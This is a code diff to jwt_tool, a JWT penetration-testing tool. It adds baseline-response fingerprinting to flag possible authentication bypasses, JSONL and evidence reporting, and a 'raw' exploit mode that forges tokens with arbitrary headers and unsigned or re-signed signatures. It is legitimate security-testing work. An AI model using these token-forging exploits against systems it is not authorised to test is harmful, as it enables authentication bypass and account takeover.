@@ -58,6 +58,12 @@ except:
 DEFAULT_RATE_LIMIT  = 999999999
 DEFAULT_RATE_PERIOD = 60
 
+# RESPONSE ORACLE / REPORTING STATE
+BASELINE      = None   # fingerprint of the original token's response
+REPORT_HANDLE = None   # open JSONL report, or None
+EVIDENCE_DIR  = None   # directory for per-test request/response captures
+REDACT_TOKEN  = False  # replace token values in evidence files with a hash stub
+
 def cprintc(textval, colval):
     if not args.bare:
         cprint(textval, colval)
@@ -151,7 +157,7 @@ def sendToken(token, cookiedict, track, headertoken="", postdata=None):
     if not postdata:
         postdata = config['argvals']['postData']
     url = config['argvals']['targetUrl']
-    headers = {'User-agent': config['customising']['useragent']}
+    headers = {'User-agent': config['customising']['useragent']+" "+track}
     if headertoken:
         for eachHeader in headertoken:
             headerName, headerVal = eachHeader.split(":",1)
@@ -174,7 +180,8 @@ def sendToken(token, cookiedict, track, headertoken="", postdata=None):
                 response = requests.get(url, headers=headers, cookies=cookiedict, proxies=proxies, verify=False, allow_redirects=redirBool)
         if int(response.elapsed.total_seconds()) >= 9:
             cprintc("HTTP response took about 10 seconds or more - could be a sign of a bug or vulnerability", "cyan")
-        return [response.status_code, len(response.content), response.content]
+        return [response.status_code, len(response.content), response.content,
+                response.headers, response.elapsed.total_seconds(), response.request]
     except requests.exceptions.ProxyError as err:
         cprintc("[ERROR] ProxyError - check proxy is up and not set to tamper with requests\n(If proxy is not needed disable this with -np on the commandline.)\n"+str(err), "red")
         exit(1)
@@ -202,10 +209,157 @@ def strip_dict_cookies(value):
         cookiestring = cookiestring.lstrip("; ")
     return cookiestring
 
-def jwtOut(token, fromMod, desc=""):
+# ---------------------------------------------------------------------------
+# RESPONSE ORACLE - distinguish "the app returned 200" from "the app accepted
+# the token". Without this every 2xx renders green, including the login page a
+# rejected token is redirected to.
+# ---------------------------------------------------------------------------
+AUTH_FAILURE_MARKERS = ("login", "sign in", "signin", "log in", "unauthorized",
+                        "forbidden", "invalid token", "not authenticated")
+
+
+def _responseBody(resData):
+    body = resData[2] if len(resData) > 2 else b""
+    if not isinstance(body, (bytes, bytearray)):
+        body = str(body).encode("utf-8", "replace")
+    return bytes(body)
+
+
+def fingerprintResponse(resData):
+    body = _responseBody(resData)
+    match = re.search(rb"<title[^>]*>(.*?)</title>", body, re.S | re.I)
+    headers = resData[3] if len(resData) > 3 and resData[3] else {}
+    return {
+        "status": resData[0],
+        "len": resData[1],
+        "sha": hashlib.sha256(body).hexdigest()[:16],
+        "title": match.group(1).strip().decode("utf-8", "replace")[:80] if match else "",
+        "ctype": headers.get("Content-Type", ""),
+        "location": headers.get("Location", ""),
+    }
+
+
+def classifyResponse(resData, forceBaseline=False):
+    global BASELINE
+    fingerprint = fingerprintResponse(resData)
+    if forceBaseline:
+        BASELINE = fingerprint
+        return "BASELINE", fingerprint
+    if resData[0] >= 500:
+        return "ERROR", fingerprint
+    if BASELINE is None:
+        return ("OK" if 200 <= resData[0] < 300 else "SENT"), fingerprint
+    if fingerprint["status"] == BASELINE["status"] and fingerprint["sha"] == BASELINE["sha"]:
+        return "UNCHANGED", fingerprint
+    if 300 <= fingerprint["status"] < 400:
+        return "REDIRECT", fingerprint
+    if BASELINE["status"] < 400 and fingerprint["status"] >= 400:
+        return "REJECTED", fingerprint
+    if BASELINE["status"] >= 400 and fingerprint["status"] >= 400:
+        return "STILL-BLOCKED", fingerprint
+    if BASELINE["status"] >= 400 and fingerprint["status"] < 300:
+        return "BYPASS?", fingerprint
+    if fingerprint["status"] < 300:
+        return "DIFF-2XX", fingerprint
+    return "DIFF", fingerprint
+
+
+def responseBanner(resData):
+    body = _responseBody(resData).decode("utf-8", "replace").lower()
+    for marker in AUTH_FAILURE_MARKERS:
+        if marker in body:
+            return "auth-failure-marker:" + marker
+    return ""
+
+
+def writeReportRecord(logID, fromMod, desc, token, resData, resVerdict, resFp):
+    if REPORT_HANDLE is None:
+        return
+    record = {
+        "ts": datetime.now().isoformat(timespec="seconds"),
+        "log_id": logID,
+        "module": fromMod,
+        "desc": desc,
+        "verdict": resVerdict,
+        "status": resFp.get("status"),
+        "len": resFp.get("len"),
+        "delta_len": (resFp.get("len") - BASELINE["len"]) if BASELINE else None,
+        "sha": resFp.get("sha"),
+        "title": resFp.get("title"),
+        "content_type": resFp.get("ctype"),
+        "location": resFp.get("location"),
+        "elapsed_s": round(resData[4], 3) if len(resData) > 4 and resData[4] is not None else None,
+        "banner": responseBanner(resData),
+        "token_sha": hashlib.sha256(token.encode()).hexdigest()[:16],
+        "token_parts": len(token.split(".")),
+        "target": config['argvals'].get('targetUrl', ""),
+    }
+    try:
+        REPORT_HANDLE.write(json.dumps(record) + "\n")
+        REPORT_HANDLE.flush()
+    except (OSError, ValueError):
+        pass
+
+
+def writeEvidence(logID, fromMod, resVerdict, token, resData):
+    if EVIDENCE_DIR is None:
+        return
+    lines = ["# jwt_tool evidence " + logID,
+             "time: " + datetime.now().isoformat(timespec="seconds"),
+             "module: " + fromMod,
+             "verdict: " + resVerdict,
+             "baseline: " + (json.dumps(BASELINE, sort_keys=True) if BASELINE else "none"),
+             "",
+             "## token",
+             ("<redacted sha256:" + hashlib.sha256(token.encode()).hexdigest()[:16] + ">") if REDACT_TOKEN else token,
+             "",
+             "## request (requests.PreparedRequest, as transmitted)"]
+    prepared = resData[5] if len(resData) > 5 else None
+    if prepared is not None:
+        lines.append(prepared.method + " " + prepared.url)
+        for headerName, headerValue in prepared.headers.items():
+            if REDACT_TOKEN and headerName.lower() in ("authorization", "cookie"):
+                headerValue = "<redacted>"
+            lines.append(headerName + ": " + str(headerValue))
+        if prepared.body:
+            lines.append("")
+            body = prepared.body.decode("utf-8", "replace") if isinstance(prepared.body, (bytes, bytearray)) else str(prepared.body)
+            lines.append(body[:8000])
+    else:
+        lines.append("not captured")
+    lines.extend(["", "## response", "status: " + str(resData[0])])
+    for headerName, headerValue in (resData[3] if len(resData) > 3 and resData[3] else {}).items():
+        lines.append(headerName + ": " + str(headerValue))
+    lines.append("")
+    bodyText = _responseBody(resData).decode("utf-8", "replace")
+    lines.append(bodyText[:20000])
+    if len(bodyText) > 20000:
+        lines.append("[truncated: 20000 of " + str(len(bodyText)) + " characters]")
+    try:
+        with open(os.path.join(EVIDENCE_DIR, logID + ".txt"), "w", encoding="utf-8") as handle:
+            handle.write("\n".join(lines))
+    except OSError:
+        pass
+
+
+def ensureBaseline():
+    if BASELINE is not None:
+        return
+    if config['argvals'].get('targetUrl', "") == "":
+        return
+    cprintc("[*] Capturing baseline response from the original token...", "cyan")
+    jwtOut(jwt, "Baseline (original token)", "Prescan: baseline fingerprint", baseline=True)
+    if BASELINE is None:
+        cprintc("[!] Baseline could not be captured - verdicts fall back to status codes only", "yellow")
+
+
+def jwtOut(token, fromMod, desc="", baseline=False):
     genTime = datetime.now().strftime('%Y-%m-%d %H:%M:%S')
     idFrag = genTime+str(token)
     logID = "jwttool_"+hashlib.md5(idFrag.encode()).hexdigest()
+    resData = None
+    resVerdict = "OFFLINE"
+    resFp = {}
     if config['argvals']['targetUrl'] != "":
         curTargetUrl = config['argvals']['targetUrl']
         p = re.compile(r'eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*')
@@ -254,18 +408,25 @@ def jwtOut(token, fromMod, desc=""):
                 cprintc("[-] No substitution occurred - check that a token is included in a cookie/header in the request", "red")
                 # cprintc(headertoken, cookietoken, "cyan")
                 exit(1)
-        if config['argvals']['canaryvalue']:
-            if config['argvals']['canaryvalue'] in str(resData[2]):
-                cprintc("[+] FOUND \""+config['argvals']['canaryvalue']+"\" in response:\n"+logID + " " + fromMod + " Response Code: " + str(resData[0]) + ", " + str(resData[1]) + " bytes", "green")
-            else:
-                cprintc(logID + " " + fromMod + " Response Code: " + str(resData[0]) + ", " + str(resData[1]) + " bytes", "cyan")
+        resVerdict, resFp = classifyResponse(resData, baseline)
+        deltaStr = ""
+        if BASELINE is not None and not baseline:
+            delta = resData[1] - BASELINE["len"]
+            if delta != 0:
+                deltaStr = " (" + ("+" if delta > 0 else "") + str(delta) + "b)"
+        outLine = logID + " " + fromMod + " Response Code: " + str(resData[0]) + ", " + str(resData[1]) + " bytes" + deltaStr + " [" + resVerdict + "]"
+        if config['argvals']['canaryvalue'] and config['argvals']['canaryvalue'] in str(resData[2]):
+            cprintc("[+] FOUND \""+config['argvals']['canaryvalue']+"\" in response:\n"+outLine, "green")
+        elif resVerdict == "BYPASS?":
+            cprintc("[+] " + outLine, "green")
+        elif resVerdict in ("UNCHANGED", "REJECTED", "STILL-BLOCKED"):
+            cprintc(outLine, "white")
+        elif resVerdict == "ERROR":
+            cprintc(outLine, "yellow")
         else:
-            if 200 <= resData[0] < 300:
-                cprintc(logID + " " + fromMod + " Response Code: " + str(resData[0]) + ", " + str(resData[1]) + " bytes", "green")
-            elif 300 <= resData[0] < 400:
-                cprintc(logID + " " + fromMod + " Response Code: " + str(resData[0]) + ", " + str(resData[1]) + " bytes", "cyan")
-            elif 400 <= resData[0] < 600:
-                cprintc(logID + " " + fromMod + " Response Code: " + str(resData[0]) + ", " + str(resData[1]) + " bytes", "red")
+            cprintc(outLine, "cyan")
+        if args.bare:
+            print(token)
     else:
         if desc != "":
             cprintc(logID+" - "+desc, "cyan")
@@ -276,6 +437,9 @@ def jwtOut(token, fromMod, desc=""):
         curTargetUrl = "Not sent"
     additional = "[Commandline request: "+' '.join(sys.argv[0:])+']'
     setLog(token, genTime, logID, fromMod, curTargetUrl, additional)
+    if resData is not None:
+        writeReportRecord(logID, fromMod, desc, token, resData, resVerdict, resFp)
+        writeEvidence(logID, fromMod, resVerdict, token, resData)
     try:
         config['argvals']['rescode'],config['argvals']['ressize'],config['argvals']['rescontent'] = str(resData[0]),str(resData[1]),str(resData[2])
     except:
@@ -1724,6 +1888,7 @@ def preScan():
 
 def runScanning():
     cprintc("Running Scanning Module:", "cyan")
+    ensureBaseline()
     preScan()
     if config['argvals']['scanMode'] == "pb":
         scanModePlaybook()
@@ -1781,8 +1946,77 @@ def runExploits():
             else:
                 cprintc("No Public Key provided (-pk)\n", "red")
                 parser.print_usage()
+        elif args.exploit == "raw":
+            rawHeaderToken()
+
+
+def loadRawHeader():
+    source = args.rawheader
+    if source.startswith("@"):
+        try:
+            with open(source[1:], "r", encoding="utf-8") as handle:
+                source = handle.read()
+        except OSError as err:
+            cprintc("Could not read raw header file: " + str(err), "red")
+            exit(1)
+    return source.strip()
+
+
+def signRawSegments(signingInput):
+    sigType = config['argvals']['sigType'].lower()
+    hashLength = int(sigType[2:]) if sigType[2:].isdigit() else 256
+    hashMap = {256: hashlib.sha256, 384: hashlib.sha384, 512: hashlib.sha512}
+    if sigType[0:2] == "hs":
+        key = ""
+        if args.password:
+            key = config['argvals']['key']
+        elif args.keyfile:
+            key = open(config['argvals']['keyFile']).read()
+        signature = hmac.new(key.encode(), signingInput, hashMap[hashLength]).digest()
+    elif sigType[0:2] in ("rs", "ps"):
+        key = RSA.importKey(open(config['crypto']['privkey']).read())
+        hashObj = {256: SHA256, 384: SHA384, 512: SHA512}[hashLength].new(signingInput)
+        signer = PKCS1_v1_5.new(key) if sigType[0:2] == "rs" else pss.new(key)
+        signature = signer.sign(hashObj)
+    elif sigType[0:2] == "es":
+        key = ECC.import_key(open(config['crypto']['ecprivkey']).read())
+        hashObj = {256: SHA256, 384: SHA384, 512: SHA512}[hashLength].new(signingInput)
+        signature = DSS.new(key, 'fips-186-3').sign(hashObj)
+    else:
+        cprintc("Unsupported -S option for raw header mode: " + config['argvals']['sigType'], "red")
+        exit(1)
+    return base64.urlsafe_b64encode(signature).decode('UTF-8').strip("=")
+
+
+def rawHeaderToken():
+    if not args.rawheader:
+        cprintc("Raw header mode requires a header JSON with -hr", "red")
+        exit(1)
+    rawHeader = loadRawHeader()
+    try:
+        parsedHeader = json.loads(rawHeader)
+    except ValueError as err:
+        cprintc("Raw header is not valid JSON: " + str(err), "red")
+        exit(1)
+    if not isinstance(parsedHeader, dict):
+        cprintc("Raw header must be a JSON object, got " + type(parsedHeader).__name__, "red")
+        exit(1)
+    if "alg" not in parsedHeader:
+        cprintc("[!] Raw header has no 'alg' claim - most verifiers will reject this token", "yellow")
+    headB64 = base64.urlsafe_b64encode(rawHeader.encode()).decode('UTF-8').strip("=")
+    payloadB64 = base64.urlsafe_b64encode(json.dumps(paylDict, separators=(",", ":")).encode()).decode('UTF-8').strip("=")
+    signingInput = (headB64 + "." + payloadB64).encode()
+    if config['argvals']['sigType']:
+        signatureB64 = signRawSegments(signingInput)
+        desc = "Raw header token, signed with " + config['argvals']['sigType']
+    else:
+        signatureB64 = ""
+        desc = "Raw header token with an empty signature"
+    jwtOut(headB64 + "." + payloadB64 + "." + signatureB64, "Exploit: raw header", desc)
+
 
 def runActions():
+    ensureBaseline()
     if args.tamper:
         tamperToken(paylDict, headDict, sig)
         exit(1)
@@ -1869,6 +2103,14 @@ if __name__ == '__main__':
                         help="text string that contains all the data to be sent in a POST request")
     parser.add_argument("-cv", "--canaryvalue", action="store",
                         help="text string that appears in response for valid token (e.g. \"Welcome, ticarpi\")")
+    parser.add_argument("-hr", "--rawheader", action="store",
+                        help="EXPLOIT -X raw: header JSON (literal, or @file) encoded verbatim\n(combine with -S to sign, or omit for an empty signature)")
+    parser.add_argument("-rep", "--report", action="store",
+                        help="write one JSONL record per test to this file (verdict, status, size delta, timing)")
+    parser.add_argument("-evd", "--evidence", action="store",
+                        help="write per-test request/response captures into this directory")
+    parser.add_argument("--redact", action="store_true",
+                        help="replace token values in evidence files with a sha256 stub")
     parser.add_argument("-np", "--noproxy", action="store_true",
                         help="disable proxy for current request (change in jwtconf.ini if permanent)")
     parser.add_argument("-nr", "--noredir", action="store_true",
@@ -1914,6 +2156,24 @@ if __name__ == '__main__':
     parser.add_argument("-v", "--verbose", action="store_true",
                         help="When parsing and printing, produce (slightly more) verbose output.")
     args = parser.parse_args()
+    if args.redact:
+        REDACT_TOKEN = True
+    if args.report:
+        try:
+            reportDir = os.path.dirname(os.path.abspath(args.report))
+            if reportDir:
+                os.makedirs(reportDir, exist_ok=True)
+            REPORT_HANDLE = open(args.report, "a", encoding="utf-8")
+        except OSError as err:
+            print("Could not open report file: " + str(err))
+            exit(1)
+    if args.evidence:
+        try:
+            os.makedirs(args.evidence, exist_ok=True)
+            EVIDENCE_DIR = args.evidence
+        except OSError as err:
+            print("Could not create evidence directory: " + str(err))
+            exit(1)
     if not args.bare:
         printLogo()
     try:
@@ -2092,9 +2352,9 @@ if __name__ == '__main__':
         else:
             config['argvals']['scanMode'] = args.mode
     if args.exploit:
-        if args.exploit not in ['a', 'n', 'b', 's', 'i', 'k', 'p']:
+        if args.exploit not in ['a', 'n', 'b', 's', 'i', 'k', 'p', 'raw']:
             parser.print_usage()
-            cprintc("\nPlease choose an exploit (e.g. -X a):\na = alg:none\nn = null signature\nb = blank password accepted in signature\np = 'psychic signature' accepted in ECDSA signing\ns = spoof JWKS (specify JWKS URL with -ju, or set in jwtconf.ini to automate this attack)\nk = key confusion (specify public key with -pk)\ni = inject inline JWKS", "red")
+            cprintc("\nPlease choose an exploit (e.g. -X a):\na = alg:none\nn = null signature\nb = blank password accepted in signature\np = 'psychic signature' accepted in ECDSA signing\ns = spoof JWKS (specify JWKS URL with -ju, or set in jwtconf.ini to automate this attack)\nk = key confusion (specify public key with -pk)\ni = inject inline JWKS\nraw = raw header JSON (-hr) encoded verbatim - covers x5u/x5c/x5t/cty and fields with no dedicated exploit\n(combine raw with -S to sign)", "red")
             exit(1)
         else:
             config['argvals']['exploitType'] = args.exploit
